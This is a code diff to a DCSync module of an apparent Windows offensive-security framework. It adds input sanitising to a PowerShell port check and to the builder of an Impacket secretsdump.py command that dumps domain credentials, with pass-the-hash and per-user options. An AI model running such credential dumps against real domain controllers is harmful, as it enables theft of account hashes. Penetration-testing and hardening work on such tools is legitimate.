@@ -75,6 +75,7 @@ from winxploit.core.module_result import (
     CredentialInfo,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -639,10 +640,11 @@ class DCSyncModule(BaseModule):
     async def _check_port(self, session: Any, host: str, port: int) -> bool:
         """Return ``True`` if *host*:*port* is reachable."""
         try:
+            safe_host = sanitize_command_arg(host)
             stdout, _, rc = await self._exec(
                 session,
                 f"powershell -NoProfile -Command "
-                f"\"(Test-NetConnection -ComputerName {host} -Port {port} "
+                f"\"(Test-NetConnection -ComputerName {safe_host} -Port {port} "
                 f"-WarningAction SilentlyContinue).TcpTestSucceeded\"",
             )
             return rc == 0 and stdout.strip().lower() == "true"
@@ -721,15 +723,25 @@ class DCSyncModule(BaseModule):
         output_file: str | None = None,
     ) -> str:
         """Build the Impacket ``secretsdump.py`` command string for DCSync."""
-        auth = f"{domain}/{username}:{password}" if password else f"{domain}/{username}"
+        safe_domain = sanitize_command_arg(domain)
+        safe_username = sanitize_command_arg(username)
+        safe_rhost = sanitize_command_arg(rhost)
 
-        parts = ["secretsdump.py", auth, f"-dc-ip {rhost}"]
+        if password:
+            safe_pw = sanitize_command_arg(password)
+            auth = f"{safe_domain}/{safe_username}:{safe_pw}"
+        else:
+            auth = f"{safe_domain}/{safe_username}"
+
+        parts = ["secretsdump.py", auth, f"-dc-ip {safe_rhost}"]
 
         if ntlm_hash:
-            parts.append(f"-hashes {self._normalize_ntlm_hash(ntlm_hash)}")
+            safe_hash = sanitize_command_arg(ntlm_hash)
+            parts.append(f"-hashes {self._normalize_ntlm_hash(safe_hash)}")
 
         if target_user and not all_users:
-            parts.append(f"-just-dc-user {target_user}")
+            safe_target = sanitize_command_arg(target_user)
+            parts.append(f"-just-dc-user {safe_target}")
 
         if just_dc_ntlm:
             parts.append("-just-dc-ntlm")
@@ -737,10 +749,11 @@ class DCSyncModule(BaseModule):
             parts.append("-just-dc")
 
         if output_file:
-            parts.append(f"-outputfile {output_file}")
+            safe_output = sanitize_command_arg(output_file)
+            parts.append(f"-outputfile {safe_output}")
 
         # Target specification
-        parts.append(f"@{rhost}")
+        parts.append(f"@{safe_rhost}")
 
         return " ".join(parts)
 
